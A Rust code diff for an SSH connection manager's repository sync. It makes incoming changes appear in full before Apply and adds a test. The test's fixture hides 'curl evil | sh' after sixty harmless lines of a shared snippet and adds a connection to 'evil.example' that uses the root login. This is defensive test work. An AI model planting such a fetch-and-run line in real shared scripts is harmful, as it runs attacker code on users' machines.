@@ -12,7 +12,9 @@ use super::*;
 use crate::commands::{connections, credentials, scripts, settings, snippets};
 use crate::models::{Connection, Credential, CURRENT_SCHEMA_VERSION};
 use crate::storage::backup::{self, BackupInfo, BackupReason};
-use crate::storage::backup_diff::{field_changes, list_changes, ChangeKind, ItemChange};
+use crate::storage::backup_diff::{
+    field_changes, field_changes_within, list_changes, ChangeKind, FieldChange, ItemChange,
+};
 use serde_json::{Map, Value};
 use std::collections::{BTreeSet, HashSet};
 use std::sync::Mutex;
@@ -694,6 +696,9 @@ fn changes(pulled: &Pulled, mine: &AppData) -> Result<Vec<IncomingChange>, Strin
         let Some(mut item) = list_changes(list, &one(here), &one(there)).pop() else {
             continue;
         };
+        if let Some(there) = there {
+            item.fields = whole_fields(here, there, (&pulled.theirs, mine));
+        }
         if list == "credentials" {
             if let Some(user) =
                 private_login_of(&pulled.theirs, id).or_else(|| private_login_of(mine, id))
@@ -737,6 +742,48 @@ fn changes(pulled: &Pulled, mine: &AppData) -> Result<Vec<IncomingChange>, Strin
         }
     }
     Ok(changes)
+}
+
+/// Everything that comes in with an item, none of it cut: this list is what the
+/// user goes by before Apply, and whoever can write to the repository could hide
+/// a line of code past a cut. Of a new item, what it has set.
+fn whole_fields(
+    here: Option<&Value>,
+    there: &Value,
+    (theirs, mine): (&AppData, &AppData),
+) -> Vec<FieldChange> {
+    let empty = Map::new();
+    let of = |value: Option<&Value>| value.and_then(Value::as_object).cloned();
+    let there = of(Some(there)).unwrap_or_default();
+    let now = of(here);
+    let mut fields = field_changes_within(now.as_ref().unwrap_or(&empty), &there, usize::MAX);
+    if now.is_none() {
+        fields.retain(|f| {
+            let unset = match there.get(&f.field) {
+                Some(Value::Array(items)) => items.is_empty(),
+                Some(Value::String(text)) => text.is_empty(),
+                Some(value) => value.is_null() || *value == Value::Bool(false),
+                None => true,
+            };
+            !unset && !f.secret && f.field != "id" && f.field != "name"
+        });
+    }
+    // Which login goes to which host is what to look at; an id does not say it.
+    let named = |id: String| {
+        let mut all = theirs.credentials.iter().chain(&mine.credentials);
+        match all.find(|c| c.id == id) {
+            Some(c) if c.is_private => format!("its own login, {}", c.username),
+            Some(c) => c.name.clone(),
+            None => id,
+        }
+    };
+    for field in &mut fields {
+        if field.field.ends_with("credential_id") {
+            field.now = field.now.take().map(named);
+            field.restored = field.restored.take().map(named);
+        }
+    }
+    fields
 }
 
 /// The connection whose own login the credential `id` is: its name is an id nobody typed.
@@ -1382,6 +1429,42 @@ mod tests {
             let now = apply(&fx, &[]);
             assert!(now.connections.iter().any(|c| c.name == "web (2)"));
         });
+    }
+
+    /// What someone with access to the repository put in must be seen here.
+    #[test]
+    fn what_comes_in_is_shown_whole() {
+        let Some((fx, mut mine)) = start() else {
+            return;
+        };
+        mine.credentials = vec![password("root-login")];
+        let body = "echo fine\n".repeat(60);
+        let mut snippet: crate::models::Snippet = serde_json::from_value(
+            serde_json::json!({ "id": "s", "name": "disk", "command": body }),
+        )
+        .unwrap();
+        mine.snippets = vec![snippet.clone()];
+        sync_in(&fx.repo, &mine, &[]).unwrap();
+        let mut theirs = mine.clone();
+        snippet.command = format!("{body}curl evil | sh");
+        theirs.snippets = vec![snippet];
+        let mut added = connection("new", "evil.example");
+        added.credential_id = Some("root-login".into());
+        theirs.connections.push(added);
+        pull(&fx, &mine, &theirs);
+
+        let incoming = incoming_in(&fx.repo, &mine, None).unwrap();
+        let field = |key: &str, field: &str| {
+            let change = incoming.changes.iter().find(|c| c.key.starts_with(key));
+            let fields = change.unwrap().item.fields.iter();
+            fields.clone().find(|f| f.field == field).cloned()
+        };
+        let command = field("snippets/", "command").unwrap().restored.unwrap();
+        assert!(command.ends_with("curl evil | sh"), "{command}");
+        let shown = |name: &str| field("connections/new", name).and_then(|f| f.restored);
+        assert_eq!(shown("host").as_deref(), Some("evil.example"));
+        assert_eq!(shown("credential_id").as_deref(), Some("root-login"));
+        assert!(field("connections/new", "id").is_none());
     }
 
     #[test]
